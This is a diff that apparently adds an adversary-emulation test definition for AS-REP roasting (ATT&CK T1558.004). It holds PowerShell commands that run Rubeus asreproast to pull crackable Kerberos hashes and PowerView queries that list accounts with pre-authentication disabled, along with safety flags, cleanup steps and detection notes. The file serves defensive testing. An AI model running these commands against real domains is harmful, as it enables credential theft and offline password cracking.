@@ -1,0 +1,154 @@
+attack_technique: T1558.004
+display_name: 'Steal or Forge Kerberos Tickets: AS-REP Roasting'
+tactics:
+  - credential-access
+description: Adversaries request Kerberos AS-REP responses for accounts that do not require pre-authentication and
+  crack them offline to recover passwords.
+defenses:
+  - Requiring Kerberos pre-authentication on every account.
+  - Long, random passwords on any account that cannot use it.
+tests:
+  - id: 02ba1911-0eb4-4fd5-b9fe-e56b81d8186c
+    name: AS-REP roasting with Rubeus loaded through PowerSharpPack
+    description: Loads Rubeus into PowerShell with PowerSharpPack's Invoke-Rubeus and runs asreproast with hashcat
+      output.
+    source:
+      type: art
+      art_guid: 8c385f88-4d47-4c9a-814d-93d9deec8c71
+      art_name: WinPwn - PowerSharpPack - Kerberoasting Using Rubeus
+      changes: Invoke-Rubeus comes from the manifest pinned to a fixed commit (ART loads it from master); the hashes
+        stay out of reports; success checks Rubeus ran its AS-REP roasting action.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    dependencies:
+      - tool: invoke-rubeus
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        . "#{tool:invoke-rubeus}"
+        $out = Invoke-Rubeus -Command "asreproast /format:hashcat /nowrap" | Out-String
+        $n = ([regex]::Matches($out, "\$krb5asrep\$")).Count
+        Write-Output "Rubeus finished; $n hash(es) returned"
+        if ($out -notmatch "AS-REP roasting") { exit 1 }
+        exit 0
+    success_criteria: Rubeus runs its AS-REP roasting action to the end.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: AS-REQ without pre-authentication for many accounts from one workstation (4768 with pre-authentication
+        type 0), LDAP queries for userAccountControl with DONT_REQ_PREAUTH (4194304), and Rubeus asreproast on endpoints.
+      false_positives: Accounts that legitimately lack pre-authentication are rare and should be fixed; vulnerability
+        scanners may query the flag.
+    references:
+      - https://attack.mitre.org/techniques/T1558/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.004/T1558.004.yaml
+
+  - id: 4d485957-3e73-46e4-abbe-ffba19afdbed
+    name: AS-REP roasting with Rubeus
+    description: Runs Rubeus asreproast, which asks the domain controller for AS-REP responses for accounts without
+      Kerberos pre-authentication and saves them as crackable hashes.
+    source:
+      type: art
+      art_guid: 615bd568-2859-41b5-9aed-61f6a88e48dd
+      art_name: Rubeus asreproast
+      changes: Rubeus comes from the manifest, pinned to the commit ART uses; the hashes go to a private folder, stay
+        out of reports and are deleted in cleanup (ART leaves them in its payloads folder); success checks Rubeus
+        completed (finding no roastable account is still a run).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    dependencies:
+      - tool: rubeus-art
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1558.004" | Out-Null
+        $out = & "#{tool:rubeus-art}" asreproast /outfile:"$env:TEMP\simtest-T1558.004\rubeus_output.txt" 2>&1 | Out-String
+        $n = ([regex]::Matches($out, "\[\*\] SamAccountName")).Count
+        Write-Output "Rubeus finished; $n roastable account(s) found"
+        if ($out -notmatch "Action: AS-REP roasting") { exit 1 }
+        exit 0
+    success_criteria: Rubeus runs its AS-REP roasting action to the end.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1558.004" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1558.004")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: AS-REQ without pre-authentication for many accounts from one workstation (4768 with pre-authentication
+        type 0), LDAP queries for userAccountControl with DONT_REQ_PREAUTH (4194304), and Rubeus asreproast on endpoints.
+      false_positives: Accounts that legitimately lack pre-authentication are rare and should be fixed; vulnerability
+        scanners may query the flag.
+    references:
+      - https://attack.mitre.org/techniques/T1558/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.004/T1558.004.yaml
+
+  - id: 612b20c4-d071-42fc-984b-4b01334100e3
+    name: Accounts without Kerberos pre-authentication listed with PowerView
+    description: 'Lists domain accounts that do not require Kerberos pre-authentication with PowerView''s Get-DomainUser
+      -PreauthNotRequired: the targets for AS-REP roasting.'
+    source:
+      type: art
+      art_guid: d6139549-7b72-4e48-9ea1-324fc9bdf88a
+      art_name: Get-DomainUser with PowerView
+      changes: PowerView comes from the hash-pinned manifest at the commit ART uses (ART loads it with IEX from GitHub);
+        success checks the LDAP query ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    dependencies:
+      - tool: powerview-f94a5d2
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    execute:
+      shell: powershell
+      command: |
+        . "#{tool:powerview-f94a5d2}"
+        try { $u = @(Get-DomainUser -PreauthNotRequired -Properties distinguishedname -ErrorAction Stop) } catch { Write-Error $_; exit 1 }
+        $u | Select-Object -ExpandProperty distinguishedname
+        Write-Output "$($u.Count) account(s) without pre-authentication"
+        exit 0
+    success_criteria: The query runs (the list can be empty).
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: AS-REQ without pre-authentication for many accounts from one workstation (4768 with pre-authentication
+        type 0), LDAP queries for userAccountControl with DONT_REQ_PREAUTH (4194304), and Rubeus asreproast on endpoints.
+      false_positives: Accounts that legitimately lack pre-authentication are rare and should be fixed; vulnerability
+        scanners may query the flag.
+    references:
+      - https://attack.mitre.org/techniques/T1558/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.004/T1558.004.yaml
